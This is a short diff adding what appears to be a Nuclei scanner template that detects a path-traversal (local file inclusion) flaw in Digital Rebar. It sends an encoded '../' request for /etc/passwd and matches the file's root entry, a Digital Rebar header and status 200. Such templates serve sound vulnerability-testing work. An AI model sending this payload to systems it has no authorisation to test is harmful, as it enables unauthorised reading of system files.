@@ -1,0 +1,28 @@
+id: digitalrebar-traversal
+info:
+  name: Digital Rebar - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - rackn
+  - digitalrebar
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:.*:0:0
+  - type: word
+    part: header
+    condition: or
+    words:
+    - 'X-Drp-Sha256sum:'
+  - type: status
+    status:
+    - 200
